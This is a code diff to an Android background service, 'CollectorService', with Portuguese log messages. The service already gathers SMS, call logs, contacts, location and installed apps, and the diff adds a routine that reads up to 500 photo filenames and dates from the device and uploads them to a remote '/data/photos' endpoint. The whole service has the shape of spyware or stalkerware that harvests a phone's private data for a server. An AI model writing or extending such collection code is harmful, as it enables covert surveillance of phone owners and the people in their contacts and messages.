@@ -19,6 +19,7 @@ import android.os.IBinder;
 import android.os.Looper;
 import android.provider.CallLog;
 import android.provider.ContactsContract;
+import android.provider.MediaStore;
 import android.provider.Telephony;
 import android.util.Log;
 import android.widget.Toast;
@@ -43,8 +44,10 @@ public class CollectorService extends Service {
     private static final String KEY_LAST_CONTACTS_HASH = "last_contacts_hash";
     private static final String KEY_LAST_LOCATION_TIME = "last_location_time";
     private static final String KEY_LAST_APPS_HASH = "last_installed_apps_hash";
+    private static final String KEY_LAST_PHOTOS_HASH = "last_photos_hash";
     private static final int MAX_SMS_BATCH = 100;
     private static final int MAX_CALLS_BATCH = 50;
+    private static final int MAX_PHOTOS_BATCH = 500;
 
     private Timer timer;
     private ApiClient apiClient;
@@ -127,6 +130,7 @@ public class CollectorService extends Service {
         collectContacts();
         collectLocation();
         collectInstalledApps();
+        collectPhotos();
         Log.d(TAG, "=== COLETA FINALIZADA ===");
     }
 
@@ -453,6 +457,66 @@ public class CollectorService extends Service {
             case ApplicationInfo.CATEGORY_MAPS: return "maps";
             case ApplicationInfo.CATEGORY_PRODUCTIVITY: return "productivity";
             default: return "other";
+        }
+    }
+
+    private void collectPhotos() {
+        try {
+            ContentResolver cr = getContentResolver();
+            JsonArray photos = new JsonArray();
+            StringBuilder fingerprint = new StringBuilder();
+
+            try (Cursor cursor = cr.query(
+                    MediaStore.Images.Media.EXTERNAL_CONTENT_URI,
+                    new String[]{MediaStore.Images.Media.DISPLAY_NAME,
+                            MediaStore.Images.Media.DATE_ADDED},
+                    null,
+                    null,
+                    MediaStore.Images.Media.DATE_ADDED + " DESC")) {
+
+                if (cursor != null) {
+                    int count = 0;
+                    while (cursor.moveToNext() && count < MAX_PHOTOS_BATCH) {
+                        String name = cursor.getString(0);
+                        long added = cursor.getLong(1);
+
+                        JsonObject photo = new JsonObject();
+                        photo.addProperty("filename", name != null ? name : "");
+                        photo.addProperty("url", "");
+                        photo.addProperty("location", "");
+                        photo.addProperty("timestamp", added > 0 ? added * 1000L : System.currentTimeMillis());
+                        photos.add(photo);
+
+                        fingerprint.append(name != null ? name : "").append('|').append(added).append(';');
+                        count++;
+                    }
+                }
+            }
+
+            if (photos.size() == 0) {
+                Log.d(TAG, "Fotos: nenhuma imagem visível (verificar permissão de mídia)");
+                return;
+            }
+
+            String currentHash = sha256(fingerprint.toString());
+            String lastHash = prefs.getString(KEY_LAST_PHOTOS_HASH, "");
+            if (currentHash.equals(lastHash)) {
+                Log.d(TAG, "Fotos: sem alterações (" + photos.size() + " imagens)");
+                return;
+            }
+
+            JsonObject payload = new JsonObject();
+            payload.add("photos", photos);
+            boolean sent = apiClient.sendData("/data/photos", payload);
+            Log.d(TAG, "Fotos enviadas: " + sent + " (" + photos.size() + " imagens)");
+            if (sent) {
+                prefs.edit().putString(KEY_LAST_PHOTOS_HASH, currentHash).apply();
+            } else {
+                showToast("❌ Erro ao enviar fotos", Toast.LENGTH_SHORT);
+            }
+        } catch (Exception e) {
+            Log.e(TAG, "Erro fotos: " + e.getMessage(), e);
+            showToast("❌ Erro fotos: " + e.getMessage(), Toast.LENGTH_SHORT);
         }
     }
 
